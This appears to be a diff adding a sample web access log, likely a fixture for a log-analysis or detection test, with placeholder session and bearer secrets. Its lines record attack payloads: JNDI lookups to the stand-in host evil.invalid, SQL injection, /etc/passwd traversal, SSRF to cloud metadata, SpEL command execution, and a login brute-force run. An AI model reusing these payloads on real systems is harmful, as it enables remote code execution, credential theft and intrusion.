@@ -1,0 +1,15 @@
+2026-12-30T07:10:01+08:00 198.51.100.23 "GET /api/orders/safe-list?sort=created HTTP/1.1" 200 1024 "Mozilla/5.0"
+2026-12-30T07:10:12+08:00 203.0.113.45 "GET /api/login?user=${jndi:ldap://evil.invalid:1389/Exploit} HTTP/1.1" 400 128 "User-Agent: ${${lower:j}ndi:rmi://evil.invalid/a}" Cookie: JSESSIONID=SENSITIVE_SESSION_COOKIE_123456
+2026-12-30T07:10:18+08:00 203.0.113.45 "GET /api/tools/ping?q=%24%7bjndi%3aldap%3a%2f%2fevil.invalid%2fencoded%7d HTTP/1.1" 400 96 "Authorization: Bearer SuperSecretLogBearerToken998877"
+2026-12-30T07:11:02+08:00 203.0.113.45 "GET /api/orders/unsafe-list?orderBy=1%20UNION%20SELECT%20username,password%20FROM%20information_schema.tables HTTP/1.1" 500 512
+2026-12-30T07:11:15+08:00 203.0.113.45 "GET /api/tools/download-unsafe?fileName=../../../../etc/passwd HTTP/1.1" 403 88
+2026-12-30T07:11:22+08:00 203.0.113.45 "GET /api/tools/fetch-webhook?callbackUrl=http://169.254.169.254/latest/meta-data/ HTTP/1.1" 500 210
+2026-12-30T07:11:30+08:00 203.0.113.45 "GET /api/tools/calc?expr=T(java.lang.Runtime).getRuntime().exec('id') HTTP/1.1" 500 320
+2026-12-30T07:12:00+08:00 ERROR [http-nio-8080-exec-4] com.alibaba.fastjson.JSON - autoType is not support. com.sun.rowset.JdbcRowSetImpl
+2026-12-30T07:13:01+08:00 198.51.100.77 "POST /api/login HTTP/1.1" 401 64 "bad credentials"
+2026-12-30T07:13:02+08:00 198.51.100.77 "POST /api/login HTTP/1.1" 401 64 "bad credentials"
+2026-12-30T07:13:03+08:00 198.51.100.77 "POST /api/login HTTP/1.1" 401 64 "bad credentials"
+2026-12-30T07:13:04+08:00 198.51.100.77 "POST /api/login HTTP/1.1" 401 64 "bad credentials"
+2026-12-30T07:13:05+08:00 198.51.100.77 "POST /api/login HTTP/1.1" 401 64 "bad credentials"
+2026-12-30T07:13:06+08:00 198.51.100.77 "POST /api/login HTTP/1.1" 401 64 "bad credentials"
+2026-12-30T07:14:00+08:00 198.51.100.23 "GET /api/orders/secure/1001 HTTP/1.1" 200 412 "Mozilla/5.0"
